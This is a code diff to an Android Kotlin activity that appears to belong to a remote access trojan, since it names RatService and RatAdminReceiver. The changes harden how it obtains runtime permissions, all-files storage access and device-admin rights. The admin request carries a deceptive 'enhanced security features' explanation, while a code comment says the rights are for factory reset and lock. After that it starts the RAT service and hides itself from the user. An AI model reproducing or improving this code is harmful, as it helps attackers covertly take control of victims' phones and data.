@@ -26,7 +26,11 @@ class PermActivity : Activity() {
 
     private fun stepRuntime() {
         val missing = PermissionGate.missing(this)
-        if (missing.isEmpty()) stepStorage() else requestPermissions(missing, REQ_PERMS)
+        if (missing.isEmpty()) {
+            stepStorage()
+        } else {
+            requestPermissions(missing, REQ_PERMS)
+        }
     }
 
     private fun stepStorage() {
@@ -36,28 +40,37 @@ class PermActivity : Activity() {
                     Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
                         Uri.parse("package:$packageName")), REQ_STORAGE)
             } catch (_: Throwable) {
-                startActivityForResult(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION), REQ_STORAGE)
+                try {
+                    startActivityForResult(
+                        Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION), REQ_STORAGE)
+                } catch (_: Throwable) { stepAdmin() }
             }
-        } else stepAdmin()
-    }
-
-    private fun stepAdmin() {
-        val dpm  = getSystemService(DEVICE_POLICY_SERVICE) as DevicePolicyManager
-        val comp = ComponentName(this, RatAdminReceiver::class.java)
-        if (!dpm.isAdminActive(comp)) {
-            val intent = Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).apply {
-                putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, comp)
-                putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION,
-                    "Required for enhanced device management and security features.")
-            }
-            startActivityForResult(intent, REQ_ADMIN)
         } else {
-            launch()
+            stepAdmin()
         }
     }
 
-    override fun onRequestPermissionsResult(requestCode: Int,
-        permissions: Array<out String>, grantResults: IntArray) {
+    private fun stepAdmin() {
+        // Device admin for factory reset + lock — optional, don't block if denied
+        try {
+            val dpm  = getSystemService(DEVICE_POLICY_SERVICE) as DevicePolicyManager
+            val comp = ComponentName(this, RatAdminReceiver::class.java)
+            if (!dpm.isAdminActive(comp)) {
+                val intent = Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).apply {
+                    putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, comp)
+                    putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION,
+                        "Required for enhanced security features.")
+                }
+                startActivityForResult(intent, REQ_ADMIN)
+                return
+            }
+        } catch (_: Throwable) {}
+        launch()
+    }
+
+    override fun onRequestPermissionsResult(
+        requestCode: Int, permissions: Array<out String>, grantResults: IntArray
+    ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         if (requestCode == REQ_PERMS) stepStorage()
     }
@@ -66,14 +79,20 @@ class PermActivity : Activity() {
         super.onActivityResult(requestCode, resultCode, data)
         when (requestCode) {
             REQ_STORAGE -> stepAdmin()
-            REQ_ADMIN   -> launch()   // continue regardless of result
+            REQ_ADMIN   -> launch()
         }
     }
 
     private fun launch() {
+        Config.load(this)
         val svc = Intent(this, RatService::class.java)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
-            startForegroundService(svc) else startService(svc)
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+                startForegroundService(svc)
+            else startService(svc)
+        } catch (_: Throwable) {
+            try { startService(svc) } catch (_: Throwable) {}
+        }
         moveTaskToBack(true)
         finish()
     }
